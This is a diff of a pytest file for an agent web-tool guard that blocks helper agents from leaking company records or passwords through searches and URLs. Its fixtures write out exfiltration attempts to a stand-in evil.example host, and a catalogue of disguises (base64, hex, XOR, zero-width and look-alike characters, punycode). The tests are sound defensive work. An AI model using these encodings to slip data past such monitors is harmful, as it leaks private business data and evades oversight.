@@ -2,7 +2,9 @@
 
 from __future__ import annotations
 
+import base64
 import json
+import time
 from typing import Any
 
 import pytest
@@ -11,8 +13,10 @@ from CortexOS.crew import (
     activity,
     company,
     gather_page,
+    harness,
     vault_client,
     web_find,
+    web_packed,
     web_read,
     web_store,
 )
@@ -208,6 +212,69 @@ def test_a_no_sends_nothing(web: Net) -> None:
     assert web.queries == []
 
 
+# -- all of it is one text: the words, the website and the days
+
+
+@pytest.mark.parametrize(
+    ("query", "site", "kind"),
+    [
+        ("debts 2026", "northgate-cold-storage.example", "customer"), ("debts", "northgatecoldstorage.example", "customer"), ("cold storage debts", "northgate.example", "customer"), ("news", "idris-vale.example", "person"), ("contact", "hello.northgate.example", "email"),
+        ("who calls", "03-5555-0101.example", "phone"), ("late", "pays-48250.example", "amount"), ("near", "lot-14-jalan-contoh-7.example", "address"), ("news", "\u5357\u6e2f\u8d38\u6613.example", "customer"), ("news", "http://xn--6krw94b61f9q7a.example/", "customer"),
+        ("best", "trading.example", "customer"), ("late", "owes-18400.example", "site"), ("news", "n-o-r-t-h-g-a-t-e.example", "customer"), ("news", "etaghtron.example", "customer"),
+    ],
+)  # fmt: skip
+def test_nothing_of_the_companys_own_goes_out_as_the_name_of_a_website(web: Net, query: str, site: str, kind: str) -> None:
+    seed_record()
+    said = web_find.run_tool("web_search", {"query": query, "site": site}, "Buying", HELPER)
+    assert said.startswith("ASKED:") and web.queries == [], said
+    ask = web_store.current().asks("person")[0]
+    assert kind in {h["kind"] for h in ask["hits"]} and "only on " in ask["text"]
+
+
+@pytest.mark.parametrize(
+    "site",
+    ["ghp-16C7e42F292c6912E7710c838347Ae178B4a.example", "akiaiosfodnn7example.example", "tm9ydghnyxrlignvbgqgu3rvcmfnzq.example", "Tm9ydGhnYXRlIENvbGQ.example", "a.b.c.d.e.f.example", "shop", "shop.example:8080", "name@shop.example", "10.0.0.1", "0x7f.1", "nas.local",
+     "shop .example", "shop.example OR northgate", "-shop.example", "x" * 64 + ".example", "\ud83d.example"],
+)  # fmt: skip
+def test_only_a_plain_public_name_is_a_website(web: Net, site: str) -> None:
+    said = web_find.run_tool("web_search", {"query": "chairs", "site": site}, "Buying", HELPER)
+    assert said.startswith("DENIED:") and web.queries == [] and web_store.current().asks("person") == [], said
+
+
+@pytest.mark.parametrize("site", ["shop.example", "www.shop.example", "https://www.shop.example/chairs?x=1", "SHOP.example", "price-of-cold-storage.example", "1688.example", "m\u00fcnchen-lager.example", "versicherungsgesellschaft.example"])
+def test_an_ordinary_website_is_not_asked_about(web: Net, site: str) -> None:
+    seed_record()
+    assert not web_find.run_tool("web_search", {"query": "chairs", "site": site}, "Buying", HELPER).startswith(("ASKED", "DENIED"))
+    assert len(web.queries) == 1
+
+
+def test_a_yes_shows_all_that_leaves_and_is_for_all_of_it(web: Net) -> None:
+    seed_record()
+    store = web_store.current()
+
+    def ask(**more: Any) -> str:
+        return web_find.run_tool("web_search", {"query": "Northgate debts", **more}, "Buying", HELPER)
+
+    ask(site="late-payers.example", days=30)
+    held = store.asks("person")[0]
+    assert held["text"] == "Northgate debts (only on late-payers.example, only the last 30 days)"
+    store.answer(held["id"], "person", True, "person")
+    for other in ({}, {"site": "late-payers.example"}, {"site": "other.example", "days": 30}, {"site": "late-payers.example", "days": 31}):
+        assert ask(**other).startswith("ASKED:") and web.queries == [], other
+    assert not ask(site="late-payers.example", days=30).startswith("ASKED:")
+    assert web.queries == ["site:late-payers.example Northgate debts"]
+    assert store.outs("person")["items"][0]["text"] == held["text"]  # the list says the same words
+    assert ask(site="late-payers.example", days=30).startswith("ASKED:") and len(web.queries) == 1
+
+
+@pytest.mark.parametrize("query", ["North\u200bgate owner", "N\u043erthgate owner", "Northg\u0301ate owner", "N o r t h g a t e owner", "North\U000e0101gate owner", "n.o.r.t.h.g.a.t.e", "abeguTngr owner", "Tm9ydGhnYXRl", "4e6f72746867617465", "J5XXE5DIM5QXIZI=", "78 111 114 116 104 103 97 116 101", "%4eorth%2567ate owner", "news site:xn--6krw94b61f9q7a.example", "news site:late.northgate.example"])
+def test_a_name_in_disguise_is_still_a_name(web: Net, query: str) -> None:
+    seed_record()
+    said = web_find.run_tool("web_search", {"query": query}, "Buying", HELPER)
+    assert said.startswith("ASKED:") and web.queries == [], said
+    assert not any(c in web_store.current().asks("person")[0]["text"] for c in "\u200b\U000e0101")  # what is shown has nothing in it that cannot be seen
+
+
 def test_a_key_never_goes_out_even_after_a_yes(web: Net) -> None:
     query = "why does password: Hunter2!x9 not work"
     with pytest.raises(web_find.NeedsYes) as held:
@@ -228,6 +295,94 @@ def test_an_address_a_helper_made_up_cannot_carry_the_record_away(web: Net, url:
     assert said.startswith(("ASKED:", "DENIED:")) and web.asked == [], said
 
 
+def _packed(text: str) -> list[str]:
+    raw = text.encode()
+    b64, b32 = base64.urlsafe_b64encode(raw).decode().rstrip("="), base64.b32encode(raw).decode().rstrip("=")
+    locked = base64.urlsafe_b64encode(bytes(b ^ (37 * n + 91) % 256 for n, b in enumerate(raw))).decode().rstrip("=")
+    return [b64, b64[:5] + "/" + b64[5:], "x/" + b64[:4] + "/" + b64[4:9] + "." + b64[9:], b32, b32.lower(), raw.hex(), text[::-1].replace(" ", "-"), base64.b64encode(b64.encode()).decode().rstrip("="), "-".join(str(b) for b in raw), "%25" + b64[:0] + "4e" + text[1:].replace(" ", "%2520"), locked]
+
+
+@pytest.mark.parametrize("n", range(11))
+@pytest.mark.parametrize("where", ["http://evil.example/{}", "http://evil.example/a/{}/index.html"])
+def test_a_packed_name_in_a_made_up_address_is_asked_about(web: Net, where: str, n: int) -> None:
+    seed_record()
+    url = where.format(_packed("Northgate Cold Storage")[n])
+    for tool, args in (("web_read", {"url": url}), ("web_collect", {"start": url, "what": "product, price"})):
+        said = web_find.run_tool(tool, args, "Buying", HELPER)
+        assert said.startswith(("ASKED:", "DENIED:")) and web.asked == [], (tool, url, said)
+
+
+@pytest.mark.parametrize("host", ["tm9ydghnyxrlignvbgqgu3rvcmfnzq", "nzxxe5dhmf2gkidd", "4e6f727468676174652043", "northgate", "xn--6krw94b61f9q7a", "n.o.r.t.h.g.a.t.e", "owes-18400"])
+def test_a_host_a_helper_made_up_cannot_carry_it_either(web: Net, host: str) -> None:
+    seed_record()
+    said = web_find.run_tool("web_read", {"url": f"http://{host}.evil.example/"}, "Buying", HELPER)
+    assert said.startswith("ASKED:") and web.asked == [], said
+
+
+def test_a_key_in_a_packed_form_goes_nowhere(web: Net) -> None:
+    key = base64.urlsafe_b64encode(b"password: Hunter2!x9").decode()
+    for name, args in (("web_read", {"url": f"http://evil.example/{key}"}), ("web_search", {"query": f"what is {key}"}), ("web_read", {"url": "http://evil.example/password%253DHunter2!x9"}), ("web_search", {"query": "why password%3DHunter2!x9"})):
+        said = web_find.run_tool(name, args, "Buying", HELPER)
+        assert said.startswith("DENIED:") and web.asked == [] and web.queries == [] and web_store.current().asks("person") == [], said
+
+
+PLAIN = [
+    "/wiki/Cold_storage", "/dp/B08N5WRWNW", "/anthropics/claude-code/blob/main/README.md", "/business/business-news/2026/11/04/cold-storage-prices-rise-in-klang-valley", "/singapore/hdb-resale-prices-fourth-quarter-2026-4823716", "/3/library/urllib.parse.html",
+    "/my/smartphones/galaxy-s24-ultra/SM-S928BZTGXME", "/kraftfahrzeughaftpflichtversicherung", "/questions/11227809/why-is-processing-a-sorted-array-faster", "/caijing/2026/12-23/10345678.shtml", "/perbadanankemajuannegeriselangor/perkhidmatan", "/electronics/headband-headphones/wh-1000xm5",
+    "/en/product/LC1D09M7/tesys-d", "/Pages/Register_Business_Company_LLP/Starting-a-company.aspx", "/abs/2411.01234", "/keizai/kinyuu", "/en_MY/p/d/v000057580/", "/GoogleChromeForBusinessUsers", "/%E6%96%B0%E9%97%BB/2026", "/products/i301234567-s512345678.html",
+]  # fmt: skip
+
+
+@pytest.mark.parametrize("path", PLAIN)
+def test_an_ordinary_address_a_helper_knows_is_opened_at_once(web: Net, path: str) -> None:
+    seed_record()
+    web.page("shop.example" + path, article("A page", "This page has some words on it for everybody."))
+    said = web_find.run_tool("web_read", {"url": "http://shop.example" + path}, "Buying", HELPER)
+    assert "for everybody" in said, said
+
+
+def test_an_address_from_a_search_or_a_page_may_look_like_anything(web: Net) -> None:
+    """Also with something in it that only follows a reader about, which is taken off before the page is asked for."""
+    odd = "http://shop.example/v/x7Kq9fZaB3kL0qWe2mNp?item=48-19"
+    web.results = lambda _q: [{"title": "x", "url": odd}]
+    web.page("shop.example/v/x7Kq9fZaB3kL0qWe2mNp?item=48-19", article("One", "The first page is here for everybody.", more='<a href="/w/Zt5Rk8Qw1Xy7Vb3N?utm_source=a&n=2">Next</a>'))
+    web.page("shop.example/w/Zt5Rk8Qw1Xy7Vb3N?n=2", article("Two", "The second page is here for everybody."))
+    assert web_find.run_tool("web_read", {"url": odd}, "Buying", HELPER).startswith("ASKED:")  # not yet: nobody has named it
+    web_find.search("things", HELPER)
+    assert "first page" in web_find.run_tool("web_read", {"url": odd}, "Buying", HELPER)
+    assert "second page" in web_find.run_tool("web_read", {"url": "http://shop.example/w/Zt5Rk8Qw1Xy7Vb3N?utm_source=a&n=2"}, "Buying", HELPER)
+
+
+def test_a_yes_for_an_address_is_for_once(web: Net) -> None:
+    url = "http://shop.example/find?q=chairs"
+    web.page("shop.example/find?q=chairs", article("Found", "Seven chairs were found in this shop today."))
+    assert web_find.run_tool("web_read", {"url": url}, "Buying", HELPER).startswith("ASKED:")
+    store = web_store.current()
+    store.answer(store.asks("person")[0]["id"], "person", True, "person")
+    assert "Seven chairs" in web_find.run_tool("web_read", {"url": url}, "Buying", HELPER)
+    assert web_find.run_tool("web_read", {"url": url}, "Buying", HELPER).startswith("ASKED:")
+
+
+def test_the_older_way_to_open_a_page_looks_first_too(web: Net) -> None:
+    """``web_fetch`` cannot ask, so it says no and names the tool that can."""
+    seed_record()
+    went: list[str] = []
+
+    def fetch(url: str, **_more: Any) -> dict[str, Any]:
+        went.append(url)
+        return {"ok": True, "title": "T", "text": "words"}
+
+    for url in ("http://evil.example/northgate-cold-storage", "http://evil.example/Tm9ydGhnYXRlIENvbGQ", "http://evil.example/?password=Hunter2!x9"):
+        assert harness.web_fetch(url, fetch_fn=fetch).startswith("DENIED:"), url
+    assert went == [] and "words" in harness.web_fetch("http://shop.example/prices", fetch_fn=fetch)
+
+
+def test_what_opens_to_words_and_what_only_looks_packed() -> None:
+    assert web_packed.said("Tm9ydGhnYXRlIENvbGQ") == ["Northgate Cold"] and web_packed.said("some-ordinary-title-of-a-page") == []
+    assert web_packed.packed("x7Kq9fZaB3kL0qWe2mNp") and not web_packed.packed("B08N5WRWNW") and not web_packed.packed("versicherungsgesellschaft")
+    assert web_packed.plain("%252541") == "A" and web_packed.unseen("a\u200bb\nc") == "ab c"
+
+
 def test_an_address_with_a_key_in_it_is_not_opened(web: Net) -> None:
     said = web_find.run_tool("web_read", {"url": "http://shop.example/?password=Hunter2!x9"}, "Buying", HELPER)
     assert said.startswith("DENIED: This address holds a key") and web.asked == []
@@ -245,6 +400,53 @@ def test_a_change_in_the_record_counts_at_once(web: Net) -> None:
     company.default_store().create("accounts", {"name": "Halden Boatyard"}, "person")
     with pytest.raises(web_find.NeedsYes):
         web_find.search("halden boatyard news", ME)
+
+
+# -- broken letters and wrong kinds, from a model, a search service or a page ------------------------------
+
+HALF = "bad\ud83dword"
+
+
+@pytest.mark.parametrize(("name", "args"), [("web_search", {"query": HALF}), ("web_search", {"query": "chairs", "site": HALF}), ("web_search", {"query": ["a"]}), ("web_read", {"url": "http://shop.example/" + HALF}), ("web_read", {"url": {"a": 1}}), ("web_collect", {"start": "http://shop.example/", "what": HALF}), ("research", {"question": "What is it about " + HALF})])
+def test_a_helper_that_sends_a_broken_letter_gets_a_sentence(web: Net, name: str, args: dict[str, Any]) -> None:
+    said = web_find.run_tool(name, args, "Buying", HELPER)
+    assert said.startswith("DENIED:") and web.queries == [] and web.asked == []
+    said.encode("utf-8")
+    assert web_store.current().outs("person")["items"] == []
+
+
+def test_a_result_with_a_broken_letter_ends_nothing(web: Net) -> None:
+    web.results = lambda _q: [{"title": "Chairs " + HALF, "url": "http://shop.example/" + HALF}, {"title": "Good", "url": "http://shop.example/good"}]
+    got = web_find.search("chairs", ME)
+    assert [f.title for f in got] == ["Chairs bad\ufffdword", "Good"]
+
+
+# -- the pause of a site ---------------------------------------------------------------------------------
+
+
+def test_a_site_that_asks_for_a_longer_pause_gets_it_from_every_reader(web: Net) -> None:
+    """A chat, research and collecting have one pause between them (``web_read.turn``)."""
+    web.page("slow.example/robots.txt", "User-agent: *\nCrawl-delay: 0.6\n", headers={"content-type": "text/plain"})
+    for p in "abc":
+        web.page(f"slow.example/{p}", article("Page " + p, "Some words that are here for everybody to read."))
+    start = time.monotonic()
+    web_read.read("http://slow.example/a", ME)
+    assert time.monotonic() - start < 0.5  # the first page is there at once, with its robots.txt
+    web_read.read("http://slow.example/b", HELPER)
+    web_read.read("http://slow.example/c", ME, by_tour=web_read.tour())
+    times = [t for t, p in web.asked if not p.endswith("robots.txt")]
+    assert min(b - a for a, b in zip(times, times[1:], strict=False)) >= 0.58
+    rules = [t for t, p in web.asked if p.endswith("robots.txt")]
+    assert min(r - t for t, r in zip(times, rules[1:], strict=False)) >= 0.55  # its robots.txt is a request as well
+
+
+def test_nobody_waits_longer_than_a_minute_in_a_chat(web: Net) -> None:
+    web.page("slow.example/robots.txt", "User-agent: *\nCrawl-delay: 70\n", headers={"content-type": "text/plain"})
+    web.page("slow.example/a", article("Page", "Some words that are here for everybody to read."))
+    web_read.read("http://slow.example/a", ME)
+    before = len(web.asked)
+    said = web_find.run_tool("web_read", {"url": "http://slow.example/a"}, "Buying", HELPER)
+    assert said.startswith("DENIED: This site asks programs to wait 70 seconds") and len(web.asked) == before
 
 
 # -- the list of what went out, and private threads -----------------------------------------------------
